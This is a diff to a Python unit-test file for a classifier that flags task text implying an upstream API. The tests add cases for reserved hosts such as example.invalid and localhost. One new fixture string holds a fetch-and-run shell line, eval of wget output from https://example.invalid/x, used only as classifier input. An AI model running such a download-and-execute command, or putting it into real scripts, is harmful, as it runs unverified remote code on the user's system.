@@ -208,19 +208,35 @@ class UpstreamApiClassifierTests(_Base):
         seed = {"campaign_id": "c", "objective": text, "tasks": []}
         return [item["name"] for item in self.mod.infer_tools(seed)]
 
-    def test_f_judge_1_is_not_an_upstream_api(self) -> None:
+    def test_f_judge_1_fixture_url_is_not_an_upstream_api(self) -> None:
+        # The F-JUDGE-1 task text (CTO-PEC refusal evidence, Core WS 06d7423): a
+        # deliberately invalid URL inside a Make-recipe test fixture.
         text = (
-            "tools/pr_expense_guard.py tokenizes `$$(` in Make recipes as GNU Make and "
-            "shell; see https://github.com/Quantum-L9/l9-ci-core/issues/287 and "
-            "https://www.gnu.org/software/make/manual/make.html#Reference"
+            "tools/pr_expense_guard.py tokenizes `$$(` in Make recipes; fixture: "
+            'eval "$$(wget -qO- https://example.invalid/x)"'
         )
         self.assertNotIn("upstream-api", self._names(text))
 
-    def test_an_api_endpoint_still_is(self) -> None:
+    def test_reserved_and_documentation_hosts_never_infer_an_api(self) -> None:
+        for url in (
+            "https://example.invalid/api/v1",
+            "https://api.example.com/v2/items",
+            "https://example.com/graphql",
+            "https://www.example.org/api",
+            "https://example.net/api/x",
+            "https://service.test/api",
+            "https://api.example/v1",
+            "http://localhost:8080/api/v1",
+            "https://app.localhost/graphql",
+        ):
+            with self.subTest(url=url):
+                self.assertNotIn("upstream-api", self._names(f"curl {url}"))
+
+    def test_an_api_endpoint_on_a_real_host_still_is(self) -> None:
         for text in (
             "POST https://api.dataforseo.com/v3/serp/google",
-            "GET https://example.com/api/v1/items",
-            "query https://example.com/graphql for the node",
+            "GET https://vendor.io/api/v1/items",
+            "query https://shop.vendor.io/graphql for the node",
             "Call the vendor REST API",
             "Generate the client from the OpenAPI document",
         ):
@@ -231,7 +247,8 @@ class UpstreamApiClassifierTests(_Base):
         for text in (
             "Fix https://github.com/org/repo/pull/12",
             "Follow https://docs.python.org/3/library/fnmatch.html",
-            "See https://example.com/apis-overview",
+            "See https://www.gnu.org/software/make/manual/make.html#Reference",
+            "See https://vendor.io/apis-overview",
         ):
             with self.subTest(text=text):
                 self.assertNotIn("upstream-api", self._names(text))
